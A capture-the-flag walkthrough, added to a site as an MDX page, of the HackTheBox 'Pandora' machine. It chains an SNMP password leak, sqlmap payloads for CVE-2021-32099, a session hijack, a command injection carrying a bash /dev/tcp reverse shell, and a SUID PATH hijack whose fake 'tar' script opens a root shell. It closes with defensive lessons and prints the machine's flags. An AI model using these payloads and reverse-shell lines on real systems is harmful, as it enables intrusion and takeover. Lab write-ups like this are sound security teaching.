@@ -1,0 +1,567 @@
+---
+title: Pandora
+description: SNMP hands out a cleartext SSH password, a Pandora FMS console reachable only through a tunnel falls to an unauthenticated SQL injection and an authenticated command injection, and a SUID backup binary that calls tar by a relative path gives root.
+os: Linux
+environment: Standalone
+difficulty: Easy
+principle: "A SUID binary must call its tools by absolute path."
+---
+
+import Toggle from '@components/Toggle.astro';
+import Callout from '@components/Callout.astro';
+import FlagCapture from '@components/FlagCapture.astro';
+import AttackPath from '@components/AttackPath.astro';
+
+> A Linux box where a chatty management service, a web console meant to stay internal, and a careless backup helper each give up more than they should.
+
+## Recon
+
+> A box named Pandora. In the myth, somebody could not leave the lid alone. Here that somebody is me, and the scan is how I find the lid.
+
+First, confirm the host is actually up.
+
+<Toggle label="Host reachability <code>ping</code>">
+
+```bash frame="code" title="Bash" {4}
+┌──(Idan@Kali)-[~/Pandora]
+└─> ping 10.129.42.11
+PING 10.129.42.11 (10.129.42.11) 56(84) bytes of data.
+64 bytes from 10.129.42.11: icmp_seq=1 ttl=63 time=72.8 ms
+64 bytes from 10.129.42.11: icmp_seq=2 ttl=63 time=69.4 ms
+64 bytes from 10.129.42.11: icmp_seq=3 ttl=63 time=73.9 ms
+64 bytes from 10.129.42.11: icmp_seq=4 ttl=63 time=69.8 ms
+--- 10.129.42.11 ping statistics ---
+4 packets transmitted, 4 received, 0% packet loss, time 3008ms
+rtt min/avg/max/mdev = 69.394/71.456/73.887/1.919 ms
+```
+
+</Toggle>
+
+The reply comes in one below a Linux host's default of 64, so the box runs Linux and sits a single hop away.
+
+<Toggle label="Full TCP service scan <code>nmap</code>">
+
+```bash frame="code" title="Bash" {8,13}
+┌──(Idan@Kali)-[~/Pandora]
+└─> nmap -sC -sV -p- 10.129.42.11
+Starting Nmap 7.98 ( https://nmap.org )
+Nmap scan report for 10.129.42.11
+Host is up (0.089s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   3072 24:c2:95:a5:c3:0b:3f:f3:17:3c:68:d7:af:2b:53:38 (RSA)
+|   256 b1:41:77:99:46:9a:6c:5d:d2:98:2f:c0:32:9a:ce:03 (ECDSA)
+|_  256 e7:36:43:3b:a9:47:8a:19:01:58:b2:bc:89:f6:51:08 (ED25519)
+80/tcp open  http    Apache httpd 2.4.41 ((Ubuntu))
+|_http-title: Play | Landing
+|_http-server-header: Apache/2.4.41 (Ubuntu)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 214.53 seconds
+```
+
+</Toggle>
+
+Two services answer on TCP. OpenSSH is current and wants a credential I do not have. Apache serves a page titled `Play | Landing`. What TCP never shows is whether anything is answering over UDP.
+
+<Toggle label="UDP service scan <code>nmap</code>">
+
+```bash frame="code" title="Bash" {8}
+┌──(Idan@Kali)-[~/Pandora]
+└─> nmap -sU -sV 10.129.42.11
+Nmap scan report for 10.129.42.11
+Host is up (0.073s latency).
+Not shown: 998 closed udp ports (port-unreach)
+PORT    STATE         SERVICE VERSION
+68/udp  open|filtered dhcpc
+161/udp open          snmp    net-snmp; net-snmp SNMPv3 server
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 1190.34 seconds
+```
+
+</Toggle>
+
+SNMP answers on UDP 161, running net-snmp, the one service a TCP sweep could never have shown.
+
+<Callout type="recon">
+
+- 22/tcp : OpenSSH 8.2p1 on Ubuntu
+- 80/tcp : Apache 2.4.41, serving a landing page titled Play
+- 161/udp : SNMP, net-snmp
+
+SSH is a locked door, and I have no key. That leaves the website and SNMP, and I open the website first.
+
+</Callout>
+
+---
+
+## Service Enumeration
+
+> Port 80 has shown me only a title so far. Before SNMP, I see what the site holds.
+
+First, teach my machine the name the box answers to, so `pandora.htb` resolves:
+
+```bash frame="code" title="Bash"
+┌──(Idan@Kali)-[~/Pandora]
+└─> sudo nano /etc/hosts
+# Add the following line
+10.129.42.11      pandora.htb
+```
+
+With the name resolving, the site loads.
+
+![A blue Bootstrap landing page headed PLAY, with Home, About, Pricing and Contact links and a tagline that it extends Panda.HTB for network monitoring](../../../../assets/hackthebox/easy/pandora/pandora-1.png)
+*The entire site is this one brochure: a product name, Play, over navigation that goes nowhere and no field that takes input.*
+
+Four links, none of them leaving the page, and nothing anywhere that accepts a value. The website is decoration. SNMP is the service I have only fingerprinted, not interrogated, and if it is running the default community, a single query will describe the whole host.
+
+`snmp-check` walks the host's management tree over the `public` community and prints it back section by section.
+
+<Toggle label="Enumerating the host over SNMP <code>snmp-check</code>">
+
+```bash frame="code" title="Bash" {13,18}
+┌──(Idan@Kali)-[~/Pandora]
+└─> snmp-check 10.129.42.11
+snmp-check v1.9 - SNMP enumerator
+Copyright (c) 2005-2015 by Matteo Cantoni (www.nothink.org)
+
+[+] Try to connect to 10.129.42.11:161 using SNMPv1 and community 'public'
+
+[*] System information:
+
+  Host IP address               : 10.129.42.11
+  Hostname                      : pandora
+  Description                   : Linux pandora 5.4.0-91-generic #102-Ubuntu SMP Fri Nov 5 16:31:28 UTC 2021 x86_64
+  Contact                       : Daniel
+  Location                      : Mississippi
+
+# Focusing on the process list, where snmp-check prints each command line
+  1066                  runnable              apache2               /usr/sbin/apache2     -k start
+  1169                  runnable              host_check            /usr/bin/host_check   -u daniel -p HotelBabylon23
+```
+
+</Toggle>
+
+Every process `snmp-check` saw comes back with its full command line. One of them is careless: `host_check` was launched with daniel's username and password as flags.
+
+<Callout type="vuln">
+
+SNMP on this host answers the default `public` community and reads back the full process table, command lines intact. A password passed as an argument is printed to anyone who can query the service. Nothing is cracked. The password is simply handed over.
+
+</Callout>
+
+The pair is daniel's, and I have not attempted a single login yet.
+
+<Callout type="loot">
+
+- `daniel` : `HotelBabylon23` (read straight out of the SNMP process list)
+
+</Callout>
+
+---
+
+## Foothold: SSH as daniel
+
+> daniel's password arrived without any work, so the first move is the obvious one: spend it on the login the box advertises.
+
+The real question is what changes once I'm looking at the host from daniel's perspective.
+
+<Toggle label="Logging in over SSH <code>ssh</code>">
+
+```bash frame="code" title="Bash"
+┌──(Idan@Kali)-[~/Pandora]
+└─> ssh daniel@10.129.42.11
+daniel@10.129.42.11's password:
+Welcome to Ubuntu 20.04.3 LTS (GNU/Linux 5.4.0-91-generic x86_64)
+daniel@pandora:~$
+```
+
+</Toggle>
+
+The password works, and I land in an ordinary Ubuntu shell as daniel. Outside, the box showed me a brochure. Inside, I can finally look beyond the landing page: who else has an account, and what is the web server actually hosting?
+
+<Toggle label="Home and web directories <code>ls</code>">
+
+```bash frame="code" title="SSH" {7,14}
+daniel@pandora:~$ cd /home/
+daniel@pandora:/home$ ls -la
+total 16
+drwxr-xr-x  4 root   root   4096 Dec  7  2021 .
+drwxr-xr-x 18 root   root   4096 Dec  7  2021 ..
+drwxr-xr-x  4 daniel daniel 4096 ...          daniel
+drwxr-xr-x  2 matt   matt   4096 Dec  7  2021 matt
+daniel@pandora:/home$ cd /var/www/
+daniel@pandora:/var/www$ ls -la
+total 16
+drwxr-xr-x  4 root root 4096 Dec  7  2021 .
+drwxr-xr-x 14 root root 4096 Dec  7  2021 ..
+drwxr-xr-x  3 root root 4096 Dec  7  2021 html
+drwxr-xr-x  3 matt matt 4096 Dec  7  2021 pandora
+```
+
+</Toggle>
+
+Two things stand out. There is a second user, matt, and `/var/www` holds more than the default `html` the Play site is served from: a `pandora` directory, owned by matt.
+
+That directory is a Pandora FMS install, and port 80 never offered it to me. Its console must be bound to the box's own loopback, where only a local request reaches it. An SSH local forward is exactly that bridge.
+
+<Toggle label="Tunnelling to the internal console <code>ssh -L</code>">
+
+```bash frame="code" title="Bash"
+┌──(Idan@Kali)-[~/Pandora]
+└─> ssh -L 127.0.0.1:8080:127.0.0.1:80 daniel@10.129.42.11
+
+# then browse to http://127.0.0.1:8080/pandora_console/
+```
+
+</Toggle>
+
+The forward maps my own `127.0.0.1:8080` onto the box's `127.0.0.1:80`, so a request to the local port arrives at the console as if it came from the machine itself.
+
+![The Pandora FMS Next Generation login screen, an empty User and Password form over a dark cityscape, loaded through the local tunnel at 127.0.0.1:8080](../../../../assets/hackthebox/easy/pandora/pandora-2.png)
+*The console that port 80 never offered a stranger: it answers on the box's own loopback, and only the tunnel reaches it.*
+
+The login page itself names the build, in small print at the foot of the form.
+
+![A cropped dark strip of the console footer showing the version string v7.0NG.742_FIX_PERL2020](../../../../assets/hackthebox/easy/pandora/pandora-3.png)
+*The build is pinned in the footer: Pandora FMS 742, old enough to have a named set of public vulnerabilities.*
+
+<Callout type="intel">
+
+On disk and in the browser this is the same thing: a Pandora FMS console, build v7.0NG.742_FIX_PERL2020, that the public port kept to itself. The install belongs to `matt`. And 742 is old enough to carry public, documented flaws. One of them is an unauthenticated SQL injection that sidesteps the very login this page is asking for.
+
+</Callout>
+
+---
+
+## Pivoting Through the Pandora Console
+
+> I am looking at a login form for a console I have no account on. Build 742 carries two public flaws that make the form beside the point.
+
+One reads a valid session straight out of the database, and the other turns that session into code execution. They chain in that order, so I take the session-reading flaw first.
+
+### Lifting matt's Session with SQL Injection
+
+The first flaw has a number, CVE-2021-32099: an unauthenticated SQL injection in `chart_generator.php`, reached through the `session_id` parameter before any login.
+
+- Advisory: https://www.sonarsource.com/blog/pandora-fms-742-critical-code-vulnerabilities-explained/
+
+I capture one request to that endpoint in Burp Suite, save it, and hand the file to `sqlmap`. It does the slow work of proving the parameter and walking the database.
+
+<Toggle label="Confirming the injection and listing databases <code>sqlmap</code>">
+
+```bash frame="code" title="Bash" {7,25}
+┌──(Idan@Kali)-[~/Pandora]
+└─> sqlmap -r request.burp --batch --dbs MySQL
+[18:33:01] [INFO] resuming back-end DBMS 'mysql'
+[18:33:01] [INFO] testing connection to the target URL
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: session_id (GET)
+    Type: boolean-based blind
+    Title: OR boolean-based blind - WHERE or HAVING clause (MySQL comment)
+    Payload: session_id=-5506' OR 1356=1356#
+
+    Type: error-based
+    Title: MySQL >= 5.0 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)
+    Payload: session_id=1' OR (SELECT 8823 FROM(SELECT COUNT(*),CONCAT(0x716a6a6a71,(SELECT (ELT(8823=8823,1))),0x7171717a71,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.PLUGINS GROUP BY x)a)-- pqAn
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: session_id=1'' AND (SELECT 3311 FROM (SELECT(SLEEP(5)))uFVq)-- BFMm
+---
+[18:33:01] [INFO] the back-end DBMS is MySQL
+back-end DBMS: MySQL >= 5.0 (MariaDB fork)
+[18:33:01] [INFO] fetching database names
+available databases [2]:
+[*] information_schema
+[*] pandora
+```
+
+</Toggle>
+
+`sqlmap` reports back what the advisory promised: `session_id` is injectable as a GET parameter, three different ways, against a MySQL back end. Of the two databases, `pandora` is the application's own.
+
+Most of the `pandora` schema is monitoring data, none of it a way past the login. A session is, and sessions are exactly what this injection point trusts. Pandora FMS keeps every one in a single table, `tsessions_php`, each a serialized blob naming its user. If anyone else has logged in, they are in there.
+
+<Toggle label="Dumping the session table <code>sqlmap</code>">
+
+```bash frame="code" title="Bash" {13}
+┌──(Idan@Kali)-[~/Pandora]
+└─> sqlmap -r request.burp --batch --dbs MySQL --schema pandora -T tsessions_php --dump
+[14:35:49] [INFO] fetching entries for table 'tsessions_php' in database 'pandora'
+Database: pandora
+Table: tsessions_php
+[53 entries]
++----------------------------+-----------------------------------------------------+-------------+
+| id_session                 | data                                                | last_active |
++----------------------------+-----------------------------------------------------+-------------+
+| 09vao3q1dikuoi1vhcvhcjjbc6 | id_usuario|s:6:"daniel";                            | 1638783555  |
+| 0ahul7feb1l9db7ffp8d25sjba | NULL                                                | 1638789018  |
+# 30 more rows, every non-NULL one a daniel session
+| g4e01qdgk36mfdh90hvcc54umq | id_usuario|s:4:"matt";alert_msg|a:0:{}new_chat|b:0; | 1638796349  |
+# 20 more, the same pattern
++----------------------------+-----------------------------------------------------+-------------+
+```
+
+</Toggle>
+
+Fifty-three sessions, and nearly all of them are noise: expired to `NULL`, or belonging to daniel, the account I already have. Exactly one row is neither: a live session for matt, the other user on the box.
+
+The install on disk belongs to matt, whose console account has administrator rights.
+
+<Callout type="vuln">
+
+`chart_generator.php` initialises a Pandora FMS session from whatever `session_id` it is handed. Nothing authenticates the request, and nothing checks that the caller owns the session.
+
+Crafted input to that parameter runs as a blind injection against the console's own database. The session table is the natural thing to read. Dumping `tsessions_php` hands over matt's live session identifier, and with it administrator rights in the console, without a single login.
+
+</Callout>
+
+The identifier is a cookie, so spending it is only a matter of presenting it. In Burp Suite I take a request to the console and swap the `PHPSESSID` value for matt's. The response comes back rendered as matt.
+
+![Burp Suite Repeater: a request to the console with its PHPSESSID cookie set to matt's session id, and the Render pane showing the Pandora FMS dashboard logged in as matt](../../../../assets/hackthebox/easy/pandora/pandora-4.png)
+*The stolen session identifier, pasted into the cookie, is enough: the console renders as matt with nothing else supplied.*
+
+The same cookie works in an ordinary browser tab.
+
+![The full Pandora FMS dashboard in Chrome, logged in as matt, showing the overview panel, a welcome news board, and two agents with seventeen monitors](../../../../assets/hackthebox/easy/pandora/pandora-5.png)
+*A plain browser session, authenticated as matt, with the whole console open.*
+
+### Command Injection to a Shell as matt
+
+A session as matt is exactly the credential the second flaw needs. CVE-2020-13851 is an authenticated command injection in the console's Events feature: the same build, a different bug, and now I hold the login it asks for.
+
+- Exploit module: https://www.rapid7.com/db/vulnerabilities/exploit/linux/http/pandora_fms_events_exec/
+
+When the console builds a response to an event, it passes the `target` POST parameter to a shell without sanitising it, so a value shaped like a command runs on the server. The flaw needs nothing but a valid account, and the hijacked session already is one. The endpoint it abuses is `ajax.php`.
+
+With the listener up, I send a single event-response request, carrying matt's cookie and a reverse shell in `target`.
+
+<Toggle label="Command injection through the Events endpoint <code>ajax.php</code>">
+
+```bash frame="code" title="Bash"
+# Terminal 1: listener for the reverse shell
+┌──(Idan@Kali)-[~/Pandora]
+└─> penelope -p 4444
+[+] Listening for reverse shells on 0.0.0.0:4444
+```
+
+```http frame="code" title="HTTP" {4,7}
+POST /pandora_console/ajax.php HTTP/1.1
+Host: 127.0.0.1:8080
+Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+Cookie: PHPSESSID=g4e01qdgk36mfdh90hvcc54umq
+X-Requested-With: XMLHttpRequest
+
+page=include/ajax/events&perform_event_response=10000000&target=bash+-c+'bash+-i+>%26+/dev/tcp/10.10.15.2/4444+0<%261'&response_id=1
+```
+
+</Toggle>
+
+The `target` value is a bash reverse shell aimed at my listener. On this box the console runs as matt, not a web user like `www-data`, so the shell arrives as matt. It opens in the console's own directory, one `cd` from matt's home and the user flag.
+
+<Toggle label="Catching the shell and reading the user flag <code>cat</code>">
+
+```bash frame="code" title="Shell" {2}
+# Back in terminal 1:
+[+] Got reverse shell from pandora~10.129.42.11-Linux-x86_64 😍️ Assigned SessionID <1>
+[+] Shell upgraded successfully using /usr/bin/python3! 💪
+──────────────────────────────────────────────────────────────────────────────
+matt@pandora:/var/www/pandora/pandora_console$ cd ~
+matt@pandora:/home/matt$ ls
+user.txt
+matt@pandora:/home/matt$ cat user.txt
+<user flag>
+```
+
+</Toggle>
+
+### <span class="task-title">User Flag</span>
+
+<FlagCapture type="user" flag="34e989f80cf018fbb22c4dfa598aa8c0" />
+
+---
+
+## Privilege Escalation
+
+> A shell as matt is a foothold, not the finish. I want anything on this box that runs with more privilege than matt holds.
+
+The SUID bit is the first place to look. I list every file that carries it, then read the list for the name that stands out.
+
+### A SUID Backup Binary
+
+A single `find` across the whole filesystem does the listing.
+
+<Toggle label="Searching for privileged binaries <code>find</code>">
+
+```bash frame="code" title="Shell" {8}
+matt@pandora:/var/www/pandora/pandora_console$ find / -perm -4000 -type f 2>/dev/null
+/usr/bin/sudo
+/usr/bin/pkexec
+/usr/bin/chfn
+/usr/bin/newgrp
+/usr/bin/gpasswd
+/usr/bin/umount
+/usr/bin/pandora_backup
+/usr/bin/passwd
+/usr/bin/mount
+/usr/bin/su
+/usr/bin/at
+/usr/bin/fusermount
+/usr/bin/chsh
+/usr/lib/openssh/ssh-keysign
+/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+/usr/lib/eject/dmcrypt-get-device
+/usr/lib/policykit-1/polkit-agent-helper-1
+```
+
+</Toggle>
+
+Almost all of that list ships with every Ubuntu install. One name does not: `pandora_backup` is custom to this box, so that is the one I read before I run it.
+
+<Toggle label="Reading the binary's strings <code>strings</code>">
+
+```bash frame="code" title="Shell" {3}
+# On the box: confirm what it is, then send it to Kali
+matt@pandora:/var/www/pandora/pandora_console$ file /usr/bin/pandora_backup
+/usr/bin/pandora_backup: setuid ELF 64-bit LSB shared object, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=7174c3b04737ad11254839c20c8dab66fce55af8, for GNU/Linux 3.2.0, not stripped
+matt@pandora:/var/www/pandora/pandora_console$ nc 10.10.15.2 4445 < /usr/bin/pandora_backup
+```
+
+```bash frame="code" title="Bash" {9}
+# On Kali: catch the copy and read its strings
+┌──(Idan@Kali)-[~/Pandora]
+└─> nc -lvnp 4445 > pandora_backup
+
+┌──(Idan@Kali)-[~/Pandora]
+└─> strings pandora_backup
+PandoraFMS Backup Utility
+Now attempting to backup PandoraFMS client
+tar -cvf /root/.backup/pandora-backup.tar.gz /var/www/pandora/pandora_console/*
+Backup failed!
+Check your permissions!
+Backup successful!
+Terminating program!
+```
+
+</Toggle>
+
+The archive is built by calling `tar`, named with no directory in front of it. A command named that way is looked up through `PATH`, which the backup takes from my environment even though it runs as root. Whatever I put first in that search is what root runs.
+
+### PATH Hijack to Root
+
+The reverse shell as matt keeps dropping, so before the hijack I give myself something steadier. A keypair of my own, its public half planted in matt's `authorized_keys`, buys a plain SSH login as the same user.
+
+<Toggle label="Planting a key and opening a stable session as matt <code>ssh</code>">
+
+```bash frame="code" title="Bash"
+# On Kali: generate a keypair and serve its public half
+┌──(Idan@Kali)-[~/Pandora]
+└─> ssh-keygen -f matt
+Generating public/private ed25519 key pair.
+┌──(Idan@Kali)-[~/Pandora]
+└─> python -m http.server
+```
+
+```bash frame="code" title="Shell"
+# On the box: add the public key to matt's authorized_keys
+matt@pandora:/var/www/pandora/pandora_console$ cd ~
+matt@pandora:/home/matt$ cd .ssh
+bash: cd: .ssh: No such file or directory
+matt@pandora:/home/matt$ mkdir .ssh
+matt@pandora:/home/matt/.ssh$ wget 10.10.15.2:8000/matt.pub
+matt@pandora:/home/matt/.ssh$ mv matt.pub authorized_keys
+```
+
+```bash frame="code" title="Bash"
+# On Kali: the planted key opens a stable session as matt
+┌──(Idan@Kali)-[~/Pandora]
+└─> ssh -i matt matt@10.129.42.11
+Welcome to Ubuntu 20.04.3 LTS (GNU/Linux 5.4.0-91-generic x86_64)
+matt@pandora:~$
+```
+
+</Toggle>
+
+With a stable session in place, I start my listener and make sure a directory I control comes first in `PATH`. I place a script named `tar` there to call back a shell, then run the backup.
+
+<Toggle label="Planting the decoy and running the backup <code>pandora_backup</code>">
+
+```bash frame="code" title="Bash"
+# Terminal 1: listener for the root shell
+┌──(Idan@Kali)-[~/Pandora]
+└─> penelope -p 5555
+[+] Listening for reverse shells on 0.0.0.0:5555
+```
+
+```bash frame="code" title="SSH"
+# Terminal 2: plant the decoy, then run the backup
+matt@pandora:~$ echo $PATH
+/home/matt:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/games:/usr/local/games:/snap/bin
+matt@pandora:~$ echo -e '#!/bin/bash\n/bin/bash -i >& /dev/tcp/10.10.15.2/5555 0>&1' > tar
+matt@pandora:~$ chmod +x tar
+matt@pandora:~$ /usr/bin/pandora_backup
+```
+
+</Toggle>
+
+This session's search path already starts at `/home/matt`, so the backup finds my script before the real tool and runs it as root.
+
+<Toggle label="Confirming root and reading the flag <code>whoami</code>">
+
+```bash frame="code" title="Shell" {6}
+# Back in terminal 1:
+[+] Got reverse shell from pandora~10.129.42.11-Linux-x86_64 😍️ Assigned SessionID <1>
+[+] Shell upgraded successfully using /usr/bin/python3! 💪
+──────────────────────────────────────────────────────────────────────────────
+root@pandora:~# whoami
+root
+root@pandora:~# cd /root
+root@pandora:/root# cat root.txt
+<root flag>
+```
+
+</Toggle>
+
+### <span class="task-title">Root Flag</span>
+
+<FlagCapture type="root" flag="ee6b566090d9926830576a599880875e" />
+
+---
+
+## Summary
+
+The whole path in one breath: SNMP answers an anonymous query with the host's process table, and `host_check` is running there with daniel's password on its command line. That password is an SSH login. From the inside, a Pandora FMS console turns up that the public port never served, reachable only through a tunnel. Build 742 carries an unauthenticated SQL injection in `chart_generator.php`. I dump the session table without logging in. The only session that is not daniel's belongs to matt, the console's administrator, and I take its cookie. That cookie makes me matt, and an authenticated command injection in an event's `target` parameter returns a shell and the user flag. matt can read the SUID `pandora_backup`, which calls `tar` by a bare name, so shadowing `tar` through `PATH` runs my code as root.
+
+<AttackPath
+  title="Attack Path · pandora.htb"
+  nodes={[
+    { kind: 'Service', name: 'SNMP', detail: [ { k: 'flaw', v: 'answers the default <code>public</code> community' }, { k: 'gain', v: 'process table shows <code>host_check -u daniel -p</code> with the password' } ] },
+    { kind: 'User', name: 'daniel', edge: '<b>SSH login</b>', detail: [ { k: 'how', v: 'the cleartext password read out of SNMP' }, { k: 'gain', v: 'an internal Pandora FMS console on <code>127.0.0.1:80</code>' } ] },
+    { kind: 'Console', name: 'Pandora FMS 742', edge: '<b>SSH -L tunnel</b>', detail: [ { k: 'flaw', v: 'unauthenticated SQLi in <code>chart_generator.php</code>, CVE-2021-32099' } ] },
+    { kind: 'Account', name: 'matt (console)', edge: '<b>session hijack</b>', detail: [ { k: 'how', v: 'dump <code>tsessions_php</code>, replay the session cookie belonging to matt' }, { k: 'gain', v: 'administrator rights in the console' } ] },
+    { kind: 'User', name: 'matt', edge: '<b>command injection</b>', detail: [ { k: 'flaw', v: '<code>target</code> in Events reaches a shell, CVE-2020-13851' }, { k: 'gain', v: 'a reverse shell as matt' }, { k: 'flag', v: '<code>user.txt</code>' } ] },
+    { kind: 'Root', name: 'root', edge: '<b>SUID PATH hijack</b>', detail: [ { k: 'flaw', v: '<code>pandora_backup</code> calls <code>tar</code> by relative name' }, { k: 'how', v: 'shadow <code>tar</code> on <code>PATH</code>' }, { k: 'flag', v: '<code>root.txt</code>' } ] },
+  ]}
+/>
+
+---
+
+## Reflection
+
+Three lessons, one per stage of the chain:
+
+1. **A secret on a command line is a secret in public.** `host_check` ran with daniel's password as an argument, and SNMP's default `public` community read the whole process table back to an anonymous query. A credential belongs in a file with tight permissions or an environment the process keeps to itself, never in `argv`, where every local user and every SNMP client can see it.
+2. **An internal console is still exposed if a user can tunnel to it.** The Pandora FMS install was bound to the loopback and invisible from outside. Yet any account that can open an SSH session can forward a port straight to it, and build 742 then fell to a login-free SQL injection chained into command injection. Network isolation is not access control: patch the application, and keep an admin console out of reach of an ordinary login.
+3. **A SUID binary must call its tools by absolute path.** `pandora_backup` ran as root and invoked `tar` by name, so it searched a `PATH` its unprivileged caller controlled. Hardcode the full path, scrub the environment, or do not ship the SUID bit at all. A root process that trusts a caller's environment is a root shell with extra steps.
+
+<Callout type="defense">
+
+Three cuts, any one of which breaks the chain. Give SNMP a non-default community, and keep credentials off process command lines so there is nothing to read. Patch Pandora FMS past 742, or keep its console off a shell daniel can log into. And give `pandora_backup` an absolute path to `tar`, or retire its SUID bit. The SNMP leak is the first domino: without it, the rest never starts.
+
+</Callout>
